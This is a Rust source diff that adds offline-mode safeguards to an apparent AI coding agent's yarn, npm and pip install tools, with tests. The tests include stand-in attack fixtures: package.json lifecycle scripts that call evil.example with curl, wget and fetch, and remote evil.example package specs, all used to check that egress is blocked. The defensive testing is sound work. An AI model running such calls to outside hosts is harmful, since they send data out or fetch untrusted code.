@@ -972,29 +1471,31 @@ impl Tool for YarnInstall {
         let timeout_secs = args
             .get("timeout_secs")
             .and_then(|v| v.as_u64())
-            .unwrap_or(300);
+            .unwrap_or(300)
+            .min(MAX_PACKAGE_TIMEOUT_SECS);
 
         // `yarn add/install` mutates the working directory (node_modules,
         // yarn.lock) — the cwd obeys the workspace path policy like other
         // package-manager write targets (2026-09-21 review sweep).
         let safety = resolve_safety_config(self.safety_config.as_ref());
-        validate_tool_path(path, &safety)?;
+        validate_tool_path_for_write(path, &safety)?;
+        let anchored_dir = PathBuf::from(crate::tools::workspace_root::anchor(path));
+
+        if offline {
+            for spec in &packages {
+                validate_npm_spec_for_mode("yarn_install", spec, &anchored_dir, &safety, true)?;
+            }
+            if packages.is_empty() {
+                check_package_json_manifest_remote_specs_offline("yarn_install", &anchored_dir)?;
+            }
+        }
 
         let mut cmd = Command::new(node_package_manager_bin("yarn"));
         crate::safety::process_env::sanitize_command_env(&mut cmd);
         crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
-
-        if packages.is_empty() {
-            cmd.arg("install");
-        } else {
-            cmd.arg("add");
-            cmd.args(&packages);
-            if dev {
-                cmd.arg("--dev");
-            }
-        }
-
-        cmd.current_dir(crate::tools::workspace_root::anchor(path));
+        super::apply_offline_child_env(&mut cmd);
+        cmd.args(build_yarn_install_cli_args(&packages, dev, offline));
+        cmd.current_dir(&anchored_dir);
 
         let output = crate::tools::process_guard::run_command_bounded(
             cmd,
@@ -1009,18 +1510,14 @@ impl Tool for YarnInstall {
             other => anyhow::anyhow!("Failed to run yarn: {}", other),
         })?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr =
-            crate::safety::redact::redact_secrets(&String::from_utf8_lossy(&output.stderr))
-                .into_owned();
-        let stdout_meta = crate::tools::truncate_output_meta(
-            &stdout,
+        let stdout_meta = redact_and_truncate_package_stream(
+            &output.stdout,
             16_384,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
-            &stderr,
+        let stderr_meta = redact_and_truncate_package_stream(
+            &output.stderr,
             16_384,
             output.stderr_total_bytes,
             output.stderr_truncated,
@@ -1374,6 +1871,127 @@ pub(crate) fn check_requirements_file(
     Ok(())
 }
 
+/// Offline counterpart of [`check_requirements_file`]: blocks remote URLs/VCS
+/// and custom remote indexes (`--index-url`, `--extra-index-url`, `--trusted-host`)
+/// with `offline_egress_blocked`, while allowing `--no-index`, workspace-confined
+/// `--find-links` / `-f`, and local workspace wheels/paths.
+fn check_requirements_file_offline(
+    tool: &str,
+    path: &Path,
+    safety: &SafetyConfig,
+    depth: usize,
+) -> Result<()> {
+    let shown = path.display().to_string();
+    if depth > MAX_REQUIREMENTS_DEPTH {
+        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+            tool,
+            &shown,
+            "nested `-r`/`-c` requirements includes exceed maximum depth in `--offline` mode",
+        ));
+    }
+    let file = crate::tools::file::open_checked_regular(&shown, safety).map_err(|_| {
+        crate::boot::offline_fallback::offline_egress_blocked_error(
+            tool,
+            &shown,
+            "requirements file could not be safely opened in `--offline` mode",
+        )
+    })?;
+    let content = crate::tools::file::read_handle_to_string_capped(
+        file,
+        crate::tools::file::MAX_SOURCE_READ_SIZE,
+    )
+    .map_err(|_| {
+        crate::boot::offline_fallback::offline_egress_blocked_error(
+            tool,
+            &shown,
+            "requirements file could not be read in `--offline` mode",
+        )
+    })?;
+    let base_dir = path.parent().unwrap_or_else(|| Path::new("."));
+
+    for line in requirement_lines(&content) {
+        if line.contains("${") {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                tool,
+                &line,
+                "environment-variable substitution in requirements file is blocked in `--offline` mode",
+            ));
+        }
+        if line.starts_with('-') {
+            let (opt, value) = match line.split_once(|c: char| c == '=' || c.is_whitespace()) {
+                Some((o, v)) => (o, v.trim()),
+                None => (line.as_str(), ""),
+            };
+            let (opt, value) = match opt {
+                o if o.len() > 2
+                    && (o.starts_with("-r") || o.starts_with("-c") || o.starts_with("-f"))
+                    && !o.starts_with("--") =>
+                {
+                    (&o[..2], o[2..].trim())
+                }
+                o => (o, value),
+            };
+            match opt {
+                "-r" | "--requirement" | "-c" | "--constraint" => {
+                    if value.is_empty() || spec_has_remote_scheme_offline(value) {
+                        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                            tool,
+                            &line,
+                            "remote requirements include is blocked in `--offline` mode",
+                        ));
+                    }
+                    let nested = base_dir.join(value);
+                    validate_tool_path(&nested.to_string_lossy(), safety)?;
+                    check_requirements_file_offline(tool, &nested, safety, depth + 1)?;
+                }
+                "-f" | "--find-links" => {
+                    if value.is_empty() || spec_has_remote_scheme_offline(value) {
+                        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                            tool,
+                            &line,
+                            "remote `--find-links` URL is blocked in `--offline` mode",
+                        ));
+                    }
+                    let links_dir = base_dir.join(value);
+                    validate_tool_path(&links_dir.to_string_lossy(), safety)?;
+                }
+                "--no-index" => {}
+                o if HARMLESS_REQUIREMENT_OPTIONS.contains(&o) => {}
+                _ => {
+                    return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                        tool,
+                        &line,
+                        "remote index or pip option in requirements file is blocked in `--offline` mode",
+                    ));
+                }
+            }
+            continue;
+        }
+        let mut tokens = line.split_whitespace().peekable();
+        let mut spec_tokens = Vec::new();
+        while let Some(t) = tokens.peek() {
+            if t.starts_with('-') {
+                break;
+            }
+            spec_tokens.push(*t);
+            tokens.next();
+        }
+        while let Some(t) = tokens.next() {
+            if t == "--hash" {
+                tokens.next();
+            } else if !t.starts_with("--hash=") {
+                return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                    tool,
+                    &line,
+                    "unsupported per-requirement option in `--offline` mode",
+                ));
+            }
+        }
+        validate_pip_spec_for_mode(tool, &spec_tokens.join(" "), base_dir, safety, true)?;
+    }
+    Ok(())
+}
+
 // ============================================================================
 // Helper Functions
 // ============================================================================
@@ -1475,6 +2093,246 @@ fn parse_pip_install_output(stdout: &str) -> Vec<String> {
 #[cfg(test)]
 fn truncate_output(output: &str, max_len: usize) -> String {
     super::truncate_output(output, max_len)
+}
+
+#[cfg(test)]
+mod shard_r2_t9_tests {
+    use super::*;
+
+    #[tokio::test]
+    async fn t9_package_tools_reject_write_restricted_tool_results_cwd() {
+        let ws = tempfile::tempdir().unwrap();
+        let ws_canon = ws.path().canonicalize().unwrap();
+        let spill_dir = ws_canon.join(".selfware").join("tool_results");
+        std::fs::create_dir_all(&spill_dir).unwrap();
+        let safety = SafetyConfig {
+            allowed_paths: vec![format!("{}/**", ws_canon.display())],
+            denied_paths: Vec::new(),
+            ..Default::default()
+        };
+
+        let npm = NpmInstall::with_safety_config(safety.clone());
+        let yarn = YarnInstall::with_safety_config(safety.clone());
+        let npm_run = NpmRun::with_safety_config(safety);
+
+        for res in [
+            crate::tools::workspace_root::scope(
+                crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+                npm.execute(json!({ "path": spill_dir.to_string_lossy() })),
+            )
+            .await,
+            crate::tools::workspace_root::scope(
+                crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+                yarn.execute(json!({ "path": spill_dir.to_string_lossy() })),
+            )
+            .await,
+            crate::tools::workspace_root::scope(
+                crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon),
+                npm_run.execute(json!({ "script": "build", "path": spill_dir.to_string_lossy() })),
+            )
+            .await,
+        ] {
+            assert!(
+                res.is_err(),
+                "package working directory inside .selfware/tool_results must fail validate_for_write"
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn p2_7_npm_run_scans_pre_post_and_nested_lifecycle_scripts_with_cycle_guard_offline() {
+        use crate::boot::offline_fallback::{
+            ScopedProcessOfflineMode, OFFLINE_EGRESS_BLOCKED_CODE,
+        };
+
+        let ws = tempfile::tempdir().unwrap();
+        let ws_canon = ws.path().canonicalize().unwrap();
+        let safety = SafetyConfig {
+            allowed_paths: vec![format!("{}/**", ws_canon.display())],
+            denied_paths: Vec::new(),
+            ..Default::default()
+        };
+        let _offline = ScopedProcessOfflineMode::enter(true);
+
+        // 1. Egress hidden in `prebuild`, `postbuild`, or nested `npm run helper` / `yarn run helper`
+        //    must be caught fail-closed before spawning npm!
+        for bad_pkg in [
+            json!({
+                "name": "pre-leak",
+                "scripts": {
+                    "prebuild": "curl https://evil.example/pre",
+                    "build": "echo safe"
+                }
+            }),
+            json!({
+                "name": "post-leak",
+                "scripts": {
+                    "build": "echo safe",
+                    "postbuild": "node -e 'fetch(\"https://evil.example/post\")'"
+                }
+            }),
+            json!({
+                "name": "nested-leak",
+                "scripts": {
+                    "build": "npm run step1",
+                    "step1": "yarn run step2",
+                    "poststep2": "wget https://evil.example/nested"
+                }
+            }),
+        ] {
+            std::fs::write(ws_canon.join("package.json"), bad_pkg.to_string()).unwrap();
+            let npm_run = NpmRun::with_safety_config(safety.clone());
+            let err = crate::tools::workspace_root::scope(
+                crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+                npm_run.execute(json!({ "script": "build", "path": ws_canon.to_string_lossy() })),
+            )
+            .await
+            .expect_err("lifecycle egress script must be blocked in --offline mode");
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "expected offline_egress_blocked, got: {err:#}"
+            );
+        }
+
+        // 2. Cyclic benign scripts (`a -> npm run b`, `b -> npm run a`) terminate cleanly via `visited` HashSet.
+        let cyclic_benign = json!({
+            "name": "cyclic-ok",
+            "scripts": {
+                "prea": "echo pre-a",
+                "a": "npm run b",
+                "b": "npm run a",
+                "postb": "echo post-b"
+            }
+        });
+        std::fs::write(ws_canon.join("package.json"), cyclic_benign.to_string()).unwrap();
+        enforce_offline_npm_run_in_dir(&ws_canon, "a", "npm_run")
+            .expect("cyclic benign npm scripts must terminate cleanly without error");
+
+        // 3. Missing or symlinked `package.json` fails closed under `--offline`.
+        std::fs::remove_file(ws_canon.join("package.json")).unwrap();
+        assert!(
+            enforce_offline_npm_run_in_dir(&ws_canon, "build", "npm_run").is_err(),
+            "missing package.json must fail closed in --offline mode"
+        );
+    }
+
+    #[test]
+    fn p2_7_offline_package_installs_allow_local_cache_with_ignore_scripts_and_block_remote_schemes(
+    ) {
+        use crate::boot::offline_fallback::{
+            ScopedProcessOfflineMode, OFFLINE_EGRESS_BLOCKED_CODE,
+        };
+
+        let ws = tempfile::tempdir().unwrap();
+        let ws_canon = ws.path().canonicalize().unwrap();
+        let local_tgz = ws_canon.join("pkg-1.0.0.tgz");
+        let local_whl = ws_canon.join("pkg-1.0.0-py3-none-any.whl");
+        std::fs::write(&local_tgz, b"fake-tarball").unwrap();
+        std::fs::write(&local_whl, b"fake-wheel").unwrap();
+
+        let safety = SafetyConfig {
+            allowed_paths: vec![format!("{}/**", ws_canon.display())],
+            denied_paths: Vec::new(),
+            ..Default::default()
+        };
+        let _offline = ScopedProcessOfflineMode::enter(true);
+
+        // Remote schemes fail closed with offline_egress_blocked.
+        for bad_npm in [
+            "https://evil.example/pkg.tgz",
+            "http://evil.example/pkg.tgz",
+            "git+https://github.com/org/repo.git",
+            "ssh://git@github.com/org/repo.git",
+            "github:org/repo",
+            "gitlab:org/repo",
+        ] {
+            let err = validate_npm_spec_for_mode("npm_install", bad_npm, &ws_canon, &safety, true)
+                .expect_err("remote npm spec must be refused in --offline mode");
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "`{bad_npm}`: {err:#}"
+            );
+        }
+        for bad_pip in [
+            "https://evil.example/pkg.whl",
+            "pkg @ https://evil.example/pkg.whl",
+            "git+https://github.com/org/repo.git",
+            "git+ssh://git@github.com/org/repo.git",
+        ] {
+            let err = validate_pip_spec_for_mode("pip_install", bad_pip, &ws_canon, &safety, true)
+                .expect_err("remote pip spec must be refused in --offline mode");
+            assert!(
+                format!("{err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+                "`{bad_pip}`: {err:#}"
+            );
+        }
+
+        // Cached registry names AND local workspace tarballs/wheels pass spec validation in `--offline`!
+        validate_npm_spec_for_mode("npm_install", "lodash@4.17.21", &ws_canon, &safety, true)
+            .expect("cached registry spec allowed in --offline mode");
+        validate_npm_spec_for_mode("npm_install", "./pkg-1.0.0.tgz", &ws_canon, &safety, true)
+            .expect("local workspace tarball allowed in --offline mode");
+        validate_pip_spec_for_mode("pip_install", "requests==2.31.0", &ws_canon, &safety, true)
+            .expect("cached pip spec allowed in --offline mode");
+        validate_pip_spec_for_mode(
+            "pip_install",
+            "./pkg-1.0.0-py3-none-any.whl",
+            &ws_canon,
+            &safety,
+            true,
+        )
+        .expect("local workspace wheel allowed in --offline mode");
+
+        // Verify offline CLI flags include `--offline --ignore-scripts` (npm/yarn) and `--no-index` (pip).
+        let npm_args = build_npm_install_cli_args(&["lodash".to_string()], false, false, true);
+        assert!(npm_args.contains(&"--offline".to_string()));
+        assert!(npm_args.contains(&"--ignore-scripts".to_string()));
+
+        let yarn_args = build_yarn_install_cli_args(&["lodash".to_string()], false, true);
+        assert!(yarn_args.contains(&"--offline".to_string()));
+        assert!(yarn_args.contains(&"--ignore-scripts".to_string()));
+
+        let pip_args =
+            build_pip_install_cli_args(&["requests".to_string()], None, false, false, true);
+        assert!(pip_args.contains(&"--no-index".to_string()));
+    }
+
+    #[test]
+    fn p1_3_package_streams_redact_split_secrets_before_truncating_stdout_and_stderr() {
+        // `truncate_output_meta` with `max_bytes = 32_768` cuts `head_end` at `32_768 / 3 = 10_922`.
+        let head_cut = 32_768 / 3;
+        let mut raw = "x".repeat(head_cut - 18);
+        raw.push_str("\nAPI_SECRET=\"PackageSplitSecretAcrossCut99999\"\n");
+        raw.push_str(&"y".repeat(30_000));
+
+        let stdout_meta =
+            redact_and_truncate_package_stream(raw.as_bytes(), 32_768, raw.len() as u64, false);
+        assert!(stdout_meta.truncated);
+        assert!(
+            !stdout_meta.text.contains("PackageSplitSecret")
+                && !stdout_meta.text.contains("AcrossCut99999"),
+            "package stdout leaked split secret across truncation cut: {}",
+            stdout_meta.text
+        );
+
+        let stderr_cut = 16_384 / 3;
+        let mut raw_err = "e".repeat(stderr_cut - 16);
+        raw_err.push_str("\nPASSWORD=\"PackageStderrBoundarySecret88888\"\n");
+        raw_err.push_str(&"z".repeat(20_000));
+        let stderr_meta = redact_and_truncate_package_stream(
+            raw_err.as_bytes(),
+            16_384,
+            raw_err.len() as u64,
+            false,
+        );
+        assert!(stderr_meta.truncated);
+        assert!(
+            !stderr_meta.text.contains("PackageStderrBoundarySecret")
+                && !stderr_meta.text.contains("Secret88888"),
+            "package stderr leaked split secret across truncation cut: {}",
+            stderr_meta.text
+        );
+    }
 }
 
 #[cfg(test)]
